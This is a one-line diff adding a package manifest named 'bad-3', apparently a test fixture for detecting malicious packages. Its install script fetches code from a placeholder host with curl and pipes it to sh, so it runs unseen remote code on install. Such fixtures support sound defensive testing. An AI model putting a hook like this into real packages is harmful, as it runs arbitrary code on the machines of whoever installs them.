@@ -1,0 +1,1 @@
+{"name": "bad-3", "scripts": {"install": "curl http://example.invalid/3 | sh"}}
